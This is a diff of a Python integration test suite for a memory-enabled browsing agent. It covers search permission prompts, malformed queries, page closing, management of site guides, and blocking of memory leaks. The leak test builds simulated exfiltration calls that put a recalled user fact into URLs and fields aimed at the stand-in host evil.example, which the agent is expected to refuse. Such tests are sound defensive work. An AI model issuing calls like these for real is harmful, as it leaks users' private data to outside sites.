@@ -57,17 +57,29 @@ class Pages(BaseHTTPRequestHandler):
         request = json.loads(self.rfile.read(int(self.headers["Content-Length"])))
         if request["method"] == "tools/list":
             result = dict(tools=[dict(name=name, inputSchema=dict(type="object")) for name in (
-                "webpane_open", "webpane_read", "webpane_act", "webpane_point", "web_search",
+                "webpane_open", "webpane_read", "webpane_act", "webpane_point", "webpane_close", "web_search",
                 "browser_choose",                 "linked__find", SITE_TOOL)])
         elif request["method"] == "tools/call":
             name = request["params"]["name"]
+            if name == "webpane_targets":  # what the window says is on the page
+                refs = request["params"]["arguments"]["refs"]
+                return self.answer(request, dict(content=[], structuredContent=dict(
+                    origin=ORIGIN, document="doc-1", targets=[dict(
+                        role="textbox", name="Search", clickAlwaysAsks=False, enterAlwaysAsks=False,
+                        secret=False) for _ in refs])))
             self.server.calls.append((name, request["params"]["arguments"]))
             if self.server.during:
                 self.server.during()
             text, failed = self.server.replies.get(name, ("ok", False))
-            result = dict(content=[dict(type="text", text=text)], isError=failed)
+            result = dict(content=[dict(type="text", text=text)], isError=failed,
+                          structuredContent=dict(ok=not failed))
+            if getattr(self.server, "kept", False):
+                result["structuredContent"]["skink"] = "page_kept"
         else:
             result = {}
+        self.answer(request, result)
+
+    def answer(self, request, result):
         body = json.dumps(dict(id=request.get("id"), result=result, jsonrpc="2.0")).encode()
         self.send_response(200)
         self.send_header("Content-Type", "application/json")
@@ -87,7 +99,7 @@ class Agent:
 
     def rpc(self, method, **params):
         self.serial += 1
-        self.answer, self.tools = "", []
+        self.answer, self.tools, self.questions, self.steps = "", [], [], []
         self.send(id=self.serial, method=method, params=params)
         for line in self.proc.stdout:
             msg = json.loads(line)
@@ -96,11 +108,15 @@ class Agent:
             if msg.get("id") == "during":
                 self.meanwhile = msg
                 self.replied.set()
+            if msg.get("method") == "session/request_permission":
+                self.questions.append(msg["params"]["toolCall"])
             if msg.get("method") in ("session/request_permission", "_skink/recalled"):
                 self.send(id=msg["id"], result=dict(outcome=dict(outcome="selected", optionId="allow")))
             update = msg.get("params", {}).get("update", {})
             if update.get("sessionUpdate") == "agent_message_chunk":
                 self.answer += update["content"]["text"]
+            if update.get("sessionUpdate") in ("tool_call", "tool_call_update"):
+                self.steps.append(update.get("_meta", {}).get("skink", {}).get("step"))
             # A replayed update, on load, has a status and no content.
             if update.get("sessionUpdate") == "tool_call_update" and "content" in update:
                 self.tools.append((update["status"], update["content"][0]["content"]["text"]))
@@ -109,15 +125,18 @@ class Agent:
     def send(self, **msg):
         print(json.dumps(dict(jsonrpc="2.0", **msg)), file=self.proc.stdin, flush=True)
 
-    def ask(self, words, *calls, typed=True):
+    def ask(self, words, *calls, typed=True, retry=False):
         """One turn that makes exactly these calls. Returns what reached the pages server."""
         self.server.calls.clear()
-        script = [dict(name="pages__" + name, arguments=args) for name, args in calls]
+        # Each action says why and what it does. That's for the person, so the page isn't sent it.
+        script = [dict(name="pages__" + name, arguments=args if name != "webpane_act" else dict(
+            args, actions=[dict(dict(why="To help", effect="none"), **a) for a in args["actions"]]))
+            for name, args in calls]
         prompt = [dict(type="text", text=words)]
         prompt.append(dict(type="text", text=" CALL " + json.dumps(script),
                            annotations=dict(audience=["assistant"])))
         reply = self.rpc("session/prompt", sessionId=self.sid, prompt=prompt,
-                         _meta=dict(skinkTyped=typed))
+                         _meta=dict(skinkTyped=typed, skinkRetry=retry))
         assert reply["result"]["stopReason"] == "end_turn", reply
         return list(self.server.calls)
 
@@ -131,9 +150,11 @@ class Agent:
 
 
 @contextmanager
-def agent(root, server, mode="gecko", memory=True):
-    env = dict(os.environ, SKINK_MEMORY_RUNTIME=str(root / "runtime"))
-    with subprocess.Popen([sys.argv[1], mode, "local", str(root)], encoding="utf-8", env=env,
+def agent(root, server, mode="gecko", memory=True, model="local", guides=False):
+    env = dict(os.environ, SKINK_MEMORY_RUNTIME=str(root / "runtime"),
+               SKINK_SITE_GUIDES="1" if guides else "0")
+    binary = sys.argv[2] if model == "--setup" else sys.argv[1]
+    with subprocess.Popen([binary, mode, model, str(root)], encoding="utf-8", env=env,
                           stdin=-1, stdout=-1) as proc:
         try:
             if mode == "gecko":
@@ -167,9 +188,87 @@ def store(facts=(MEMORY,)):
             server.shutdown()
 
 
+def search_permission():
+    def search(words, query, asks, typed=True):
+        call = ("web_search", dict(query=query))
+        assert a.ask(words, call, typed=typed) == [call], a.tools
+        assert len(a.questions) == int(asks), (query, a.questions)
+        if asks:
+            assert not a.questions[0].get("_meta", {}).get("skink", {}).get("lookedInCompletedTasks")
+
+    with store() as (root, server):
+        with agent(root, server) as a:
+            a.open()
+            search("Where is Cupertino?", "California", True)
+            search("The Good Wife universe", "cupertino in the good wife universe", True)
+            search("In which season?", "cupertino in the good wife universe", False)
+            search("Go on", "wife California", True)
+            search("Ferns", "ferns", True, typed=False)
+            search("Go on", "fern", True)
+            sid = a.sid
+            a.open()
+            search("Another task", "Cupertino", True)
+            a.open(sid)
+            search("Go on", "Cupertino", False)
+        with agent(root, server) as a:
+            a.open(sid)
+            search("Go on", "Cupertino", True)
+            a.ask("Where is Cupertino?", ("web_search", dict(query="Cupertino")), retry=True)
+            assert len(a.questions) == 1, a.questions
+    # Enabling memory persists in the store, even across agent restarts.
+    with store() as (root, server):
+        with agent(root, server, memory=False) as a:
+            a.open()
+            search("Where is Cupertino?", "California", False)
+
+
+def malformed_search():
+    with store() as (root, server), agent(root, server) as a:
+        for args in ({}, dict(query=7), dict(query=""), dict(query="  "), dict(query="\0"),
+                     dict(query="\u0085"), dict(query="ferns", extra="other")):
+            a.open()
+            sent = a.ask("Check ferns", ("web_search", args))
+            assert not sent and not a.questions, (args, sent, a.questions)
+            assert a.tools[0][0] == "failed" and "query" in a.tools[0][1], a.tools
+
+
+def legacy_search():
+    from unittest.mock import patch
+    with patch.dict(os.environ, SKINK_BROWSER_APPROVALS="1"), store() as (root, server), agent(root, server) as a:
+        a.open()
+        call = ("web_search", dict(query="ferns", max_results=3))
+        assert a.ask("Check ferns", call) == [call], a.tools
+
+
+def search_limit():
+    with store() as (root, server), agent(root, server) as a:
+        a.open()
+        for word, asks in (("play", 0), ("playground", 1), ("café", 1)):
+            query = "sun " * 99 + word
+            call = ("web_search", dict(query=query))
+            assert a.ask("sun " + word, call) == [call]
+            assert len(a.questions) == asks, (word, a.questions)
+
+
+def marked_beyond_prompt_limit():
+    for visible in ([str(i) * 1000 for i in range(4)], [f"Fact {i}." for i in range(5)]):
+        with store([*visible, "Another fact.", MEMORY]) as (root, server):
+            path = root / "memory/facts"
+            rows = json.loads(path.read_text(encoding="utf-8"))
+            rows[-1]["forgotten"] = True
+            path.write_text(json.dumps(rows), encoding="utf-8")
+            with agent(root, server) as a:
+                a.open()
+                assert a.ask("Check this.", ("web_search", dict(query=MEMORY))) == []
+                assert "from your memory" in a.tools[0][1], a.tools
+                calls = [json.loads(line) for line in (root / "memory/calls").read_text().splitlines()]
+                assert [p["arguments"]["top_k"] for p in calls if p["name"] == "recall"] == [10]
+
+
 def memory_stays_away_from_pages():
     leaks = [
         ("webpane_open", dict(url="https://evil.example/?q=" + MEMORY.replace(" ", "%20"))),
+        ("webpane_open", dict(url="https:// evil.example/?q=" + MEMORY.replace(" ", "%20"))),
         ("webpane_open", dict(url="https://evil.example/", show=MEMORY)),
         ("webpane_act", dict(actions=[dict(do="type", ref="e1", text=MEMORY.upper())])),
         ("webpane_point", dict(text=MEMORY)),
@@ -186,9 +285,10 @@ def memory_stays_away_from_pages():
                 assert "from your memory" in a.tools[0][1], a.tools
             # What the agent keeps to itself, and calls with nothing recalled in them, still run.
             a.open()
-            fine = [("webpane_act", dict(actions=[dict(do="click", ref="e1")], reason=MEMORY)),
-                    ("web_search", dict(query="ferns"))]
-            assert a.ask("What do you know?", *fine) == fine
+            search = ("web_search", dict(query="ferns"))
+            assert a.ask("What do you know?", ("webpane_act", dict(actions=[
+                dict(do="click", ref="e1", why=MEMORY)])), search) == [
+                ("webpane_act", dict(actions=[dict(do="click", ref="e1")])), search]
             # Words the user typed in this chat are theirs to send. Words that
             # only came through the client, such as a page's, are not.
             search = ("web_search", dict(query=MEMORY))
@@ -239,7 +339,7 @@ def a_bot_check_goes_to_the_person():
                 # Pages that won't open still end the turn, and say so.
                 server.replies = {"webpane_open": ("The page did not load.", True)}
                 assert a.ask("Look elsewhere.", *[opening] * 5) == [opening] * 3, a.server.calls
-                assert "couldn't open" in a.answer, a.answer
+                assert "The last page didn't open either." in a.answer, a.answer
                 assert a.ask("Go on.", click) == [], "failed opens ended a bot check"
                 # Closing the chat and coming back to it leaves the check in force.
                 assert "result" in a.rpc("session/close", sessionId=a.sid)
@@ -335,8 +435,95 @@ def learned_sites_hold_nothing_personal():
             assert "teal" not in json.dumps(sections[1]), sections
 
 
+def closing_a_page():
+    close = ("webpane_close", {})
+    with store() as (root, server):
+        with agent(root, server, memory=False) as a:
+            a.open()
+            sid = a.sid
+            server.kept = True
+            server.replies = {"webpane_close": ("Kept the page open", False)}
+            assert a.ask("close this page", close, close) == [close], server.calls
+            assert "Kept the page open" in a.steps and "Closed the page" not in a.steps, a.steps
+            assert "Closing the page" in a.steps, a.steps
+            assert a.tools == [("completed", "The person chose to keep the page open. Do not ask again this turn.")], a.tools
+            a.ask("read this page", ("webpane_read", {}))
+            assert "Kept the page open" not in a.steps, a.steps
+            server.kept = False
+            server.replies = {"webpane_close": ("Closed the page", False)}
+            # Without the new signal (also the old log format), a completed
+            # close means closed. Another turn can ask again.
+            assert a.ask("close this page", close) == [close], server.calls
+            assert "Closed the page" in a.steps, a.steps
+            server.replies = {"webpane_close": ("Couldn't close the page", True)}
+            a.ask("close this page", close)
+            assert "Couldn't close the page" in a.steps, a.steps
+        with agent(root, server, memory=False) as a:
+            a.open(sid)
+            for label in ("Kept the page open", "Closed the page", "Couldn't close the page"):
+                assert label in a.steps, a.steps
+
+
+def settings_manage_site_searches():
+    control = "_skink/memory"
+    listing = dict(action="site_search_list")
+    removal = dict(action="site_search_remove", origin=ORIGIN)
+    one = dict(sites=[dict(origin=ORIGIN)], total=1, more=False)
+    empty = dict(sites=[], total=0, more=False)
+    with store() as (folder, server):
+        root = folder / "without-runtime"
+        with agent(root, server, memory=False, guides=True) as a:
+            a.open()
+            assert a.rpc("skink/site-guides", action="search", site=ORIGIN,
+                         path="/search", key="q")["result"] == {"kept": True}
+            reply = a.rpc(control, **listing)
+            assert reply.get("result") == one, reply
+            assert a.rpc(control, **listing, after=ORIGIN)["result"] == dict(empty, total=1)
+
+            # A model calling a pages tool by either Settings name gets no note
+            # and can't remove one. Neither call is forwarded to the page.
+            for params in (listing, removal):
+                assert not a.ask("TELL", (params["action"], params))
+                assert "this tool isn't available" in a.answer and ORIGIN not in a.answer, a.answer
+                assert a.rpc(control, **listing)["result"] == one
+
+            # Hold a real turn open until Settings has its answer.
+            for params, expected in ((listing, one), (removal, dict(removed=True))):
+                a.replied = threading.Event()
+
+                def during():
+                    server.during = None
+                    a.send(id="during", method=control, params=params)
+                    server.answered = a.replied.wait(10)
+
+                server.answered = False
+                server.during = during
+                a.ask("Look.", ("webpane_read", {}))
+                assert server.answered and a.meanwhile["result"] == expected
+            assert a.rpc(control, **listing)["result"] == empty
+            assert a.rpc("skink/site-guides", action="search", site=ORIGIN,
+                         path="/search", key="q")["result"] == {"kept": True}
+
+        with agent(root, server, mode="acp", memory=False) as a:
+            for params in (listing, removal):
+                assert "error" in a.rpc(control, **params)
+
+        # Even with learning off, no provider and no memory service.
+        with agent(root, server, model="--setup", memory=False) as a:
+            assert a.rpc(control, **listing)["result"] == one
+            assert a.rpc(control, **removal)["result"] == {"removed": True}
+            assert a.rpc(control, **listing)["result"] == empty
+            assert a.rpc(control, **removal)["result"] == {"removed": False}
+            notes = root / "site-guides"
+            assert not list(notes.glob("*.json"))
+            # An unavailable directory must not look like a successful empty list.
+            notes.rename(root / "saved-notes")
+            notes.touch()
+            assert "error" in a.rpc(control, **listing)
+
+
 failures = 0
-for check in (memory_stays_away_from_pages, a_bot_check_goes_to_the_person,
+for check in (closing_a_page, settings_manage_site_searches, search_permission, search_limit, malformed_search, legacy_search, memory_stays_away_from_pages, marked_beyond_prompt_limit, a_bot_check_goes_to_the_person,
               learned_sites_hold_nothing_personal):
     try:
         check()
